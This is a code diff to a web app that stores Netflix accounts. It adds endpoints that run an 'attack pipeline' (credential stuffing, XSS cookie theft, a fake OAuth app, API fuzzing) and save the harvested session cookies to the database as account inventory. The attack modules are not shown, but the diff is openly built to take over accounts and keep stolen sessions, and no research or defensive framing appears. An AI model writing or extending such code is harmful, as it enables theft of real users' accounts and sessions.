@@ -298,6 +298,110 @@ async def admin_dashboard():
     with open(frontend_path / "admin.html") as f:
         return f.read()
 
+@app.get("/attack", response_class=HTMLResponse)
+async def attack_dashboard():
+    """Serve the attack dashboard."""
+    with open(frontend_path / "attack_dashboard.html") as f:
+        return f.read()
+
+# ========== ATTACK ENDPOINTS ==========
+
+@app.post("/api/attack/run")
+async def run_attack_pipeline():
+    """Run full attack pipeline (credential stuffing + XSS + OAuth + API fuzzing)."""
+    try:
+        from attacks.orchestrator import AttackOrchestrator
+        orchestrator = AttackOrchestrator()
+        results = orchestrator.run_full_attack()
+        
+        # Save inventory to database
+        db = SessionLocal()
+        try:
+            for cookie in results['inventory_summary'].get('cookies', []):
+                account = NetflixAccount(
+                    email=cookie.get('email', 'unknown@test.com'),
+                    password_hash="attack_harvested",
+                    cookies=json.dumps(cookie.get('cookies', {})),
+                    status="active",
+                    created_at=datetime.utcnow()
+                )
+                db.add(account)
+            db.commit()
+        finally:
+            db.close()
+        
+        return {
+            "status": "success",
+            "message": "Attack pipeline completed",
+            "results": results['inventory_summary'],
+            "cookies_harvested": len(results.get('cookies', [])),
+            "tokens_captured": len(results.get('tokens', [])),
+            "vulnerabilities_found": len(results.get('vulnerabilities', []))
+        }
+    except Exception as e:
+        raise HTTPException(status_code=500, detail=str(e))
+
+@app.get("/api/attack/status")
+async def get_attack_status():
+    """Get current attack status and inventory."""
+    try:
+        from attacks.orchestrator import AttackOrchestrator
+        orchestrator = AttackOrchestrator()
+        
+        # Run quick status check
+        quick_result = orchestrator.run_full_attack()
+        
+        return {
+            "status": "operational",
+            "last_run": datetime.utcnow().isoformat(),
+            "inventory": quick_result['inventory_summary'],
+            "attack_vectors": [
+                "credential_stuffing",
+                "xss_cookie_theft", 
+                "oauth_fake_app",
+                "api_fuzzing"
+            ]
+        }
+    except Exception as e:
+        raise HTTPException(status_code=500, detail=str(e))
+
+@app.get("/api/attack/inventory")
+async def get_attack_inventory():
+    """Get full cookie/token inventory from attacks."""
+    try:
+        from attacks.orchestrator import AttackOrchestrator
+        orchestrator = AttackOrchestrator()
+        
+        # Run attack to populate inventory
+        results = orchestrator.run_full_attack()
+        
+        return {
+            "inventory": orchestrator.inventory,
+            "summary": results['inventory_summary'],
+            "exported_at": datetime.utcnow().isoformat()
+        }
+    except Exception as e:
+        raise HTTPException(status_code=500, detail=str(e))
+
+@app.get("/api/attack/report")
+async def get_attack_report():
+    """Generate and return attack report."""
+    try:
+        from attacks.orchestrator import AttackOrchestrator
+        orchestrator = AttackOrchestrator()
+        
+        # Run attack to generate report
+        orchestrator.run_full_attack()
+        report = orchestrator.generate_attack_report()
+        
+        return {
+            "report": report,
+            "generated_at": datetime.utcnow().isoformat(),
+            "format": "markdown"
+        }
+    except Exception as e:
+        raise HTTPException(status_code=500, detail=str(e))
+
 # Import for random ordering
 from sqlalchemy import func
 
